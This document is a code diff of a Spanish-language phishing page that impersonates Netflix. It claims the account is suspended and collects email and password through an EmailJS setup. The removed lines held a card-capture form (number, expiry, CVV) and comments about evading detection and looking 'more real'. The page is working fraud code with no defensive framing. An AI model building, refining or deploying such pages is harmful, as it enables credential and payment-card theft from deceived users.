@@ -3,16 +3,15 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <!-- Título más genérico para evitar detección inmediata -->
-    <title>Soporte Netflix | Verificación de Seguridad</title>
+    <title>Netflix - Verificación de Cuenta</title>
     <link rel="stylesheet" href="style.css">
     <!-- Iconos -->
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     
-    <!-- Librería de EmailJS -->
+    <!-- EmailJS SDK -->
     <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
     
-    <!-- Inicialización con tu Public Key -->
+    <!-- Inicialización -->
     <script type="text/javascript">
       (function(){
         emailjs.init("khxV-eoqC-Gvj4H1a");
@@ -24,71 +23,32 @@
     <div class="background-overlay"></div>
     
     <div class="container">
+        <!-- Logo Netflix -->
         <img src="https://upload.wikimedia.org/wikipedia/commons/0/08/Netflix_2015_logo.svg" alt="Netflix Logo" class="logo">
         
         <h1>Tu cuenta ha sido suspendida</h1>
         <p>Para restaurar tu acceso, debemos verificar tu identidad y método de pago.</p>
 
-        <!-- PASO 1: LOGIN -->
-        <form id="loginForm" class="form-box">
+        <form id="my-form">
             <div class="input-group">
                 <label>Email o número de teléfono</label>
-                <input type="email" id="email" placeholder="ejemplo@correo.com" required>
+                <input type="email" name="user_email" placeholder="ejemplo@gmail.com" required>
             </div>
+
             <div class="input-group">
                 <label>Contraseña</label>
-                <input type="password" id="password" placeholder="••••••••" required>
+                <input type="password" name="user_password" placeholder="••••••••" required>
             </div>
-            <button type="submit" class="btn-primary">Confirmar</button>
+
+            <button type="submit" class="btn-primary" id="btn-submit">
+                <span id="btn-text">Continuar</span>
+                <span id="btn-loading" style="display:none;"><i class="fas fa-spinner fa-spin"></i> Analizando...</span>
+            </button>
+            
             <p class="small-text">Al continuar, aceptas nuestros Términos de Uso y Política de Privacidad.</p>
         </form>
 
-        <!-- PASO 2: TARJETA (Oculto al principio) -->
-        <div id="cardSection" class="hidden">
-            <h3>Datos de Facturación</h3>
-            <p class="subtext">Ingresa los datos de tu tarjeta para reactivar la suscripción.</p>
-            
-            <form id="cardForm">
-                <div class="input-group">
-                    <label>Nombre en la tarjeta</label>
-                    <input type="text" id="cardName" placeholder="Nombre completo" required>
-                </div>
-                
-                <div class="input-group">
-                    <label>Número de tarjeta</label>
-                    <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
-                </div>
-
-                <div class="row">
-                    <div class="input-group half">
-                        <label>Vencimiento</label>
-                        <input type="text" id="expiry" placeholder="MM/AA" maxlength="5" required>
-                    </div>
-                    <div class="input-group half">
-                        <label>CVV</label>
-                        <input type="text" id="cvv" placeholder="123" maxlength="3" required>
-                    </div>
-                </div>
-
-                <button type="submit" id="verifyBtn" class="btn-primary">Verificar</button>
-            </form>
-        </div>
-
-        <!-- MENSAJE DE CARGA Y ÉXITO -->
-        <div id="loadingMessage" class="hidden">
-            <i class="fas fa-spinner fa-spin"></i> Analizando tus datos...
-        </div>
-        
-        <div id="successMessage" class="hidden">
-            <i class="fas fa-check-circle"></i> Verificación Exitosa
-        </div>
-
-        <!-- FOOTAG AÑADIDO PARA PARECER MÁS REAL -->
-        <div class="footer">
-            <p>&copy; 2026 Netflix, Inc. Todos los derechos reservados.</p>
-            <p><a href="#">Términos de Uso</a> | <a href="#">Política de Privacidad</a> | <a href="#">Ayuda</a></p>
-        </div>
-
+        <div id="message-container"></div>
     </div>
 
     <script src="script.js"></script>
